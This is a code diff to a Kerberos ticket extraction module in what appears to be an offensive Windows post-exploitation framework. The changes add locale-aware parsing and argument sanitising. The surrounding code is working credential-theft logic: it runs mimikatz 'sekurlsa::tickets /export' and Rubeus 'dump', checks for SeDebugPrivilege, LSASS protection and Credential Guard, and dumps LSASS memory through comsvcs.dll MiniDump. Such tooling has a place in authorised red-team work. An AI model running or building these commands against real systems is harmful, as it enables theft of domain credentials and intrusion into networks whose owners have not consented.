@@ -77,6 +77,12 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.defense_check import check_credential_guard
+from winxploit.utils.locale import (
+    parse_whoami_priv,
+    parse_reg_query,
+    sanitize_command_arg,
+)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -581,14 +587,18 @@ class TicketExtractModule(BaseModule):
     # ======================================================================
 
     async def _check_sedebug_privilege(self, session: Any) -> bool | None:
-        """Check if SeDebugPrivilege is enabled in the current token."""
+        """Check if SeDebugPrivilege is enabled in the current token.
+
+        Uses locale-aware parsing to handle non-English Windows.
+        """
         try:
             stdout, _, rc = await self._exec(session, "whoami /priv")
             if rc != 0 or not stdout:
                 return None
-            for line in stdout.splitlines():
-                if "SeDebugPrivilege" in line:
-                    return "Enabled" in line
+            privileges = parse_whoami_priv(stdout)
+            for priv in privileges:
+                if priv.name == "SeDebugPrivilege":
+                    return priv.enabled
             return False
         except Exception:
             return None
@@ -596,16 +606,12 @@ class TicketExtractModule(BaseModule):
     async def _check_credential_guard(self, session: Any) -> bool | None:
         """Check if Windows Credential Guard (VBS) is active.
 
-        Looks for the ``LsaIso.exe`` process which indicates Credential
-        Guard is running.
+        Uses the comprehensive ``check_credential_guard`` utility from
+        ``defense_check`` which checks both WMI and registry.
         """
         try:
-            stdout, _, rc = await self._exec(
-                session, 'tasklist /fi "IMAGENAME eq LsaIso.exe" /fo csv /nh',
-            )
-            if rc == 0 and stdout:
-                return "LsaIso.exe" in stdout
-            return None
+            cred_guard, _ = await check_credential_guard(session)
+            return cred_guard
         except Exception:
             return None
 
@@ -613,7 +619,8 @@ class TicketExtractModule(BaseModule):
         """Check if LSASS is running as Protected Process Light.
 
         Queries the RunAsPPL registry value under
-        ``HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa``.
+        ``HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa`` using the
+        locale-aware ``parse_reg_query`` helper.
         """
         try:
             stdout, _, rc = await self._exec(
@@ -623,10 +630,14 @@ class TicketExtractModule(BaseModule):
                 "/v RunAsPPL 2>nul",
             )
             if rc == 0 and stdout:
-                match = re.search(r'RunAsPPL\s+REG_DWORD\s+(0x[0-9a-fA-F]+|\d+)', stdout)
-                if match:
-                    val = int(match.group(1), 0)
-                    return val == 1
+                reg_values = parse_reg_query(stdout)
+                for rv in reg_values:
+                    if rv.name.lower() == "runasppl":
+                        try:
+                            val = int(rv.data.strip(), 0)
+                            return val == 1
+                        except ValueError:
+                            return False
             return False
         except Exception:
             return None
@@ -637,15 +648,17 @@ class TicketExtractModule(BaseModule):
         """Check if the extraction tool is available on the target."""
         if method == "mimikatz":
             mimi_path = self.get_option("MIMIKATZ_PATH")
+            safe_path = sanitize_command_arg(mimi_path)
             stdout, _, rc = await self._exec(
-                session, f"where {mimi_path} 2>nul || dir /b {mimi_path} 2>nul",
+                session, f'where "{safe_path}" 2>nul || dir /b "{safe_path}" 2>nul',
             )
             return rc == 0 and bool(stdout.strip())
 
         elif method == "rubeus":
             rubeus_path = self.get_option("RUBEUS_PATH")
+            safe_path = sanitize_command_arg(rubeus_path)
             stdout, _, rc = await self._exec(
-                session, f"where {rubeus_path} 2>nul || dir /b {rubeus_path} 2>nul",
+                session, f'where "{safe_path}" 2>nul || dir /b "{safe_path}" 2>nul',
             )
             return rc == 0 and bool(stdout.strip())
 
@@ -689,12 +702,10 @@ class TicketExtractModule(BaseModule):
         ``client``, ``service``, ``realm``, ``expiry``, ``b64_data``, ``etype``.
         """
         mimi_path = self.get_option("MIMIKATZ_PATH")
+        safe_mimi = sanitize_command_arg(mimi_path)
 
         # Build command
-        if target_service:
-            cmd = f'{mimi_path} "privilege::debug" "sekurlsa::tickets /export" "exit"'
-        else:
-            cmd = f'{mimi_path} "privilege::debug" "sekurlsa::tickets /export" "exit"'
+        cmd = f'"{safe_mimi}" "privilege::debug" "sekurlsa::tickets /export" "exit"'
 
         stdout, stderr, rc = await self._exec(session, cmd)
         if rc != 0 and not stdout:
@@ -788,11 +799,13 @@ class TicketExtractModule(BaseModule):
         Returns a list of raw ticket dicts.
         """
         rubeus_path = self.get_option("RUBEUS_PATH")
+        safe_rubeus = sanitize_command_arg(rubeus_path)
 
         if target_service:
-            cmd = f"{rubeus_path} dump /service:{target_service} /nowrap"
+            safe_service = sanitize_command_arg(target_service)
+            cmd = f'"{safe_rubeus}" dump /service:{safe_service} /nowrap'
         else:
-            cmd = f"{rubeus_path} dump /nowrap"
+            cmd = f'"{safe_rubeus}" dump /nowrap'
 
         stdout, stderr, rc = await self._exec(session, cmd)
         if rc != 0 and not stdout:
@@ -912,9 +925,10 @@ class TicketExtractModule(BaseModule):
             return []
 
         # Step 2: Create minidump using comsvcs.dll
+        safe_dump_path = sanitize_command_arg(dump_path)
         dump_cmd = (
             f'rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump '
-            f'{lsass_pid} {dump_path} full'
+            f'{lsass_pid} "{safe_dump_path}" full'
         )
 
         stdout, stderr, rc = await self._exec(session, dump_cmd)
